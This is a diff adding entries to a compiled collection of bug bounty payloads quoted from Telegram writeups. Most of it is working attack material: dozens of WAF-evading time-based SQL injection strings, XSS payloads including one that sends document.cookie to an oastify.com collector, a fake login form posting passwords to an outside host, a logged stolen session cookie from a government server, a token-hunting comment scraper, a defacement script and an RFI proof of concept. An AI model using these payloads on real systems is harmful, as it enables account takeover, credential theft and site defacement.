@@ -5715,3 +5715,364 @@ http://example.com:2082/cpanelwebcall/<img%20src=x%20onerror="prompt(1)">aaaaaaa
 alert("hello");
 </scrip</script>t>
 ```
+
+## 326. Mastering Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+XOR(if(now()=sysdate(),sleep(7),0))XOR%23
+'or sleep(7)--#
+'or sleep(7)#
+'or sleep(7)='#
+'or sleep(7)='--
+'/*F*/or/*F*/sleep(7)='
+'or sleep(7)--%23
+'or sleep(7)%23
+'or sleep(7);%00
+or sleep(7)--+-
+or sleep(7)#
+'/*f*/or/*f*/sleep/*f*/(7)--#
+'/*f*/or/*f*/sleep/*f*/(7)#
+or sleep(7)%23
+'/*f*/or/*f*/sleep/*f*/(7)--%23
+'/*f*/or/*f*/sleep/*f*/(7)%23
+'/*f*/or/*f*/sleep/*f*/(7);%00
+or/*f*/sleep/*f*/(7)--+-
+or/*f*/sleep/*f*/(7)#
+'XOR(if(now()=sysdate(),sleep(7),0))XOR'
+'OR(if(now()=sysdate(),sleep(7),0))--#
+'OR(if(now()=sysdate(),sleep(7),0))#
+or/*f*/sleep/*f*/(7)%23
+'OR(if(now()=sysdate(),sleep(7),0))--%23
+'OR(if(now()=sysdate(),sleep(7),0))%23
+'OR(if(now()=sysdate(),sleep(7),0));%00
+OR(if(now()=sysdate(),sleep(7),0))--+-
+OR(if(now()=sysdate(),sleep(7),0))#
+OR(if(now()=sysdate(),sleep(7),0))%23
+'WAITFORDELAY'0:0:7';%00
+'WAITFORDELAY'0:0:7'#
+'WAITFORDELAY'0:0:7'%23
+'WAITFORDELAY'0:0:7';%00
+WAITFORDELAY'0:0:7'#
+WAITFORDELAY'0:0:7'%23
+WAITFORDELAY'0:0:7'--+-
+'WAITFORDELAY'0:0:7'--+-
+'WAITFORDELAY'0:0:7'='
+\/*F*/or/*f*/sleep(7)%23
+'/*f*/OR/*f*/pg_sleep(7)#
+'/*f*/OR/*f*/pg_sleep(7)%23
+'/*f*/OR/*f*/pg_sleep(7);%00
+/*f*/OR/*f*/pg_sleep(70)--+-
+/*f*/OR/*f*/pg_sleep(70)#
+/*f*/OR/*f*/pg_sleep(70)%23
+'/*f*/OR/*f*/pg_sleep(7)=';%00
+\)/*F*/or/*f*/sleep(7)%23
+\)/*F*/or/*f*/sleep(7)%23
+%E2%84%A2%27/*F*/or/*f*/sleep(7)%23
+%E2%84%A2%27/*F*/or/*f*/pg_sleep(7)%23
+%E2%84%A2%22/*F*/or/*f*/pg_sleep(7)%23
+%E2%84%A2%22/*F*/or/*f*/sleep(7)%23
+%E2%84%A2%22/*F*/or/*f*/sleep(7)--+-
+%E2%84%A2\)/*F*/or/*f*/sleep(7)--+-
+%E2%84%A2%27)/*F*/or/*f*/sleep(7)--+-
+%E2%84%A2'/*F*/or/*f*/sleep(7)='
+%E2%84%A2')/*F*/or/*f*/sleep(7)='
+payload for testing HTML/XSS/IFRAME/ATO/PHISHING
+HTMLi:
+<font color="red">ERROR 1064 (42000): You have an error in your SQL syntax;
+RXSS:
+<img src/onerror=prompt(document.cookie)>
+IFrame:
+"><iframe src="https://www.cia.gov/" style="border: 0; position:fixed; top:0; left:0; right:0; bottom:0; width:100%; height:100%">
+ATO:
+<img src=x  onerror="document.location='http://o0p70yehe4avf6728g095671asgj49sy.oastify.com?c='+document.cookie;" />
+PHISHING:
+<h3>Please login to proceed</h3> <form action=http://zgj49ubrlvka5wgrek9bc0eryi49s0io7.oastify.com>
+Username:<br><input type="username" name="username"></br>Password:<br><input type="password" name="password"></br><br>
+<input type="submit" value="Login"></br>
+```
+
+## 327. How to Earn $50k Finding Critical Vulnerabilities in Bug Bounty
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+// Example of a simple XSS test payload
+<script>alert('Potential XSS vulnerability!')</script>
+```
+
+## 328. Cisco Finesse Remote File Inclusion (CVE-2024–20405)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<?xml version="1.0" encoding="UTF-8" ?>
+<Module>
+<ModulePrefs title="__MSG_default_gadget_title__" height="0" >
+    <Require feature="pubsub-2" />
+    <Require feature="settitle" />
+    <Require feature="setprefs" />
+    <Require feature="dynamic-height" />
+    <Require feature="views" />
+    <Optional feature="content-rewrite">
+        <!-- these files will be directly served by cuic, not through shindig -->
+        <Param name="exclude-url">cuicui/gadget/report-gadget.min.js</Param>
+        <Param name="exclude-url">cuicui/gadget/report-gadget.min.css</Param>
+        <Param name="exclude-url">desktop/assets/js/finesse.min.js</Param>
+        <Param name="exclude-url">desktop/scripts/js/ccbu-third-party.min.js</Param>
+      <Param name="exclude-url">desktop/scripts/fonts/Cisco_Toolkit_Icons.woff</Param>
+      <Param name="exclude-url">desktop/scripts/fonts/CiscoSansTTRegular.woff</Param>
+      <Param name="exclude-url">desktop/scripts/fonts/Cisco_Toolkit_Icons.woff2</Param>
+      <Param name="exclude-url">desktop/scripts/fonts/Cisco_Toolkit_Icons.eot</Param>
+    </Optional>
+   
+</ModulePrefs>
+    <UserPref name="scheme" display_name="scheme" default_value=""/>
+    <UserPref name="host" display_name="host" default_value=""/>
+    <UserPref name="hostPort" display_name="hostPort" default_value=""/>
+  <Content type="html" view="default,canvas">
+   
+    <![CDATA[
+    <!DOCTYPE html>
+    <head>
+        <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+        <meta charset="UTF-8" />
+        <script type="text/javascript">
+            alert("From RFI To XSS")
+        </script>
+    </head>
+    <body class="claro" >
+    <h1>Cisco Finesse v12.6</h1>
+    </body>
+    ]]>
+  </Content>
+</Module>
+```
+
+## 329. I Found Google’s Blind Spot. They Called It “Not a Vulnerability.” I’m 19.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+async function invisibleCommentScraper() {
+    const changes = ["4035084", "4035185", "4035168"];
+    for (let id of changes) {
+        const url = `${window.location.origin}/changes/${id}/comments`;
+        try {
+            let res = await fetch(url);
+            let text = await res.text();
+            let data = JSON.parse(text.replace(")]}'", ""));
+            // Hunting for secrets, paths, or internal tokens in the cache
+            for (let file in data) {
+                data[file].forEach(c => {
+                    if (c.message.match(/bin|google|token|key|password|loas|blade/i)) {
+                        console.log(`[!!!] SECRET FOUND IN CACHE (Change ${id}, File: ${file})`);
+                    }
+                });
+            }
+        } catch (e) { /* Error handling */ }
+    }
+}
+invisibleCommentScraper();
+```
+
+## 330. Why location.href Isn’t Just a Redirect
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+// URL in the browser bar is: https://example.com/redirect?url=https://safe.com
+function redirect() {
+  const params = new URLSearchParams(location.search);
+  const dest = params.get('url');
+  location.href = dest;
+}
+redirect();
+```
+
+## 331. Why location.href Isn’t Just a Redirect
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+// Fix attempt A
+function redirect() {
+  const dest = params.get('url');
+  if (dest.includes('javascript')) {
+    return;
+  }
+  location.href = dest;
+}
+// Fix attempt B
+function redirect() {
+  const dest = params.get('url');
+  location.href = encodeURIComponent(dest);
+}
+// Fix attempt C
+function redirect() {
+  const dest = params.get('url');
+  if (!dest.startsWith('http')) {
+    return;
+  }
+  location.href = dest;
+}
+```
+
+## 332. How a Forgotten Apache Tomcat Instance Led to Session Hijacking on a Government Server
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST / HTTP/2.0
+Host: [redacted].oast.fun
+stolen_cookie=532ED9BB6E75FC0E1276BF5C22CED2C4
+poc=clickjacking-cookie-theft
+target=http://14.139.119.23:8080/examples/servlet/CookieExample
+ua=Mozilla/5.0 (X11; Linux x86_64; rv:145.0) Gecko/20100101 Firefox/145.0
+```
+
+## 333. As Luck Would Have It — tales of good fortune in bug bounty
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+{
+  "resource": {
+    "partner": "redacted",
+    "dataCenter": "redacted",
+    "environment": "redacted",
+    "accountHash": redacted,
+    "shardKey": redacted,
+    "date": "2013-09-06T15:26:34.548-0700",
+    "processorRef": "http://api.target.com/payment/processors",
+    "currencyCode": "USD",
+    "accountId": "target.com-redacted",
+    "orderId": 1234,
+    "resultCode": "Ok",
+    "transactionId": "1234",
+    "processorRespCode": "2100",
+    "processorServer": "https://redacted.com",
+    "processorClient": "prd2-app4",
+    "transactionType": "CaptureCreditCardAuth",
+    "creditCard": {
+      "oid": "target.com-1234",
+      "expmonth": "4",
+      "expyear": "2014",
+      "fullname": "Redacted",
+      "cardtype": "MC",
+      "accountoid": "target.com-1234",
+      "typeName": "paymentType",
+      "firstname": "Redacted",
+      "lastname": "Redacted",
+      "street1": "Redacted",
+      "street2": "",
+      "city": "Redacted",
+      "state": "Redacted",
+      "country": "Redacted",
+      "postalcode": "Redacted",
+      "_id": "target.com-1234",
+      "accountId": "target.com-1234"
+    },
+    "otcBreadcrumb": "redacted",
+    "_id": 1234,
+    "request": "redacted",
+    "response": "redacted",
+    "deleted": false,
+    "testAccount": false,
+    "functionalTest": false,
+    "beforeInitiateBidContexts": false,
+    "items": [],
+    "storeAddress": false,
+    "addressExists": true
+  }
+}
+```
+
+## 334. How I found Bug on NASA
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<script>
+document.head.innerHTML = `<style>* {
+  margin: 0;
+  padding: 0;
+}
+.hacked {
+  background: black;
+  color: lime;
+  height: 100vh;
+  
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  text-align: center;
+  font-size: 3rem;
+}</style>`;
+document.body.innerHTML = `
+<div class="hacked">
+  <h1>Hacked By PSYCHOMONG HACKER</h1>
+</div>
+`;
+window.addEventListener('click', e => alert('You have been hacked by PSYCHOMONG INDIA, TEST YOU, INDIAN HACKER NEVER UNDERESTIMATE US'));
+</script>
+```
+
+## 335. Bug Bounty Öğrenme Serüvenim
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1)---------------------------------------------------------------------------------------------------
+İlk olarak XssPy toolunu analiz edeceğim. "http://127.0.0.1:9090/xss3.php?username=" adresine tarama yapacağım. Programımız öncelikle url üzerindeki tüm subdomainleri tarıyor. Daha sonra urlmizin sonu black listteki uzantılarla bitiyorsa taramaya uygun değil diyor ve diğer url'ye geçiyor. Blacklist şu şekilde:
+blacklist = ['.png', '.jpg', '.jpeg', '.mp3', '.mp4', '.avi', '.gif', '.svg', '.pdf']
+Eğer blacklist kontrolünü geçtiyse mechanize kütüphanesi ile oluşturduğu browser ile urlmizi açıyor. Daha sonra url üzerindeki formları listeliyor ve hepsine tek tek payloadları uygulamaya başlıyor. Payload listemiz şu şekilde: 
+payloads = ['<svg "ons>', '" onfocus="alert(1);', 'javascript:alert(1)']
+Payloadlarımız herhangi bir encode işlemine veya filtreleme işlemine uğramadan response içinde gözüküyorsa XSS zaafiyetinin varlığı olasıdır. Programımız da bunu kontrol ediyor ve response içinde payloadımızı bulursa "XSS found" mesajını ekrana basıyor.
+2)---------------------------------------------------------------------------------------------------
+İkinci olarak xssFinder toolunu analiz edeceğim. "http://127.0.0.1:9090/xss3.php?username=" adresine tarama yapacağım. Programımız öncelikle sistemdeki tüm linkleri Crawl ediyor. Crawl ederken dışarıya yönlendiren linkleri de crawl etmesin diye host tabanlı crawling işlemi uyguluyor. Sonra linklerdeki formları buluyor. Bunu yaparken simple_html_dom kütüphanesini kullanıyor. 
+Bu toolumuz diğerlerinden biraz farklı çalışıyor. Payload aramak yerine XSS saldırılarında kullanılan kritik karakterleri arıyor. Bu kritik karakterler filtrelenmemiş işe yüksek ihtimal XSS zaafiyeti vardır prensibini izliyor. Bu kritik karakterler şu şekilde: 
+$chars = ["'", '"', "<", ">"];
+Bu karakterlerinden sayfa içinde bir sürü bulunabileceği için tararken karakterlere ön ek ekliyor. Böylece response kontrolü yaparken karakteri kendisinin gönderdiğini anlayacak. Daha sonra saldırıya başlıyor ve tüm inputlara payloadını yerleştirerek istekte bulunuyor. Response içerisinde analiz yaparak hangi karakterlerin encode edilip edilmediğine bakıyor. Eğer bizim kritik karakterlerimizden biri veya birileri encode edilmemiş ise XSS vulnerable olduğuna karar veriyor.
+3)---------------------------------------------------------------------------------------------------
+Üçüncü olarak XssScaner toolunu analiz edeceğim. "http://127.0.0.1:9090/xss3.php?username=" adresine tarama yapacağım. Programımız öncelikle girdiğimiz url'ye crawling ediyor ve 1. incelememizdeki gibi blacklist metodu ile yasaklı uzantılar ile bitip bitmediğini kontrol ediyor. Black list'imiz şöyle:
+paichu=['.css','.js?','.gif','.jpg','.png','.swf']
+Bu programımızın farkı ise input aramıyor ve tüm saldırıyı URL üzerinden yapıyor. URL kontrolünü tamamladıktan sonra payloadları denemeye başlıyor ve response içinde encode işlemine uğramayan bir payload bulursa url ve işe yarayan payloadı ekrana yazdırıyor. Payloadlar şu şekilde: 
+xsscases=['"/>"><body onload=alert(1)>','alert(1)','>\'>\"><script>window.a==1?1:alert(a=1)</script>','--></script><script>window.a==1?1:alert(a=1)</script>','\';alert(1);\'','</script><script>alert(1);//']
+```
+
+## 336. Bug Bounty Öğrenme Serüvenim
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Burp ile xss1.php'ye manual saldırı yapacağım. 
+Öncelikle Burp browserini açıyorum ve xss1.php'ye girip username form'uma bir veri giriyorum. 
+Daha sonra Burp->Proxy->HTTP history sekmesine giriyorum ve forma veri girdiğim requeste sağ tıklayıp Intruder'a gönderiyorum. 
+Intruder'ı username'e saldırı yapacak şekilde ayarlıyorum. URL encode ayarını kapatıyorum ve error handling ayarını yapıyorum. 
+XSS tespiti için ise Grep-Payloads checkbox'ını işaretliyorum. 
+Grep-Payloads sayesinde xss zaafiyeti olasılığı olan isteklerin yanında True yazacak.
+Burp ile open redirect tespitini ise şöyle yaptım. 
+Test yapacağım site üzerinde burp web browseri ile dolaşıyorum ve daha sonra Target->Site map sekmesine tıklıyorum ve status code'a filtering işlemi uyguluyorum. 
+3xx olan URL'ler önümde sıralanıyor ve intruder'a gönderiyorum. 
+Payloadlarımı yerleştiriyorum, encoding'i kapatıyorum ve follow redirections ayarını always yapıyorum. 
+Response'ları incelediğimde redirect işlemi başarılı olmuş ise open redirection zaafiyeti var tanısını koyuyorum
+```
+
+## 337. Unveiling the Secrets
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+def exam_task_handler(): 
+    payload = request.get_data(as_text=True) or '(empty payload)'  
+    print('Received task with payload: {}'.format(payload))  
+    return'Printed task payload: {}'.format(payload)
+```
+
+## 338. Unveiling the Secrets
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1. Visit the service
+2. Navigate to the /example_task_handler endpoint
+3. You will receive a "Method not allowed" error 
+   because only HTTP POST requests are allowed.
+4. Intercept the request and change the method type from GET to POST.
+    
+5. Trigger the XSS payload 
+   which will allow you to execute malicious code on your own system 
+   (Self-XSS)
+    
+6. Chain the Self-XSS vulnerability with a CSRF attack 
+   (meaningful impact)
+```
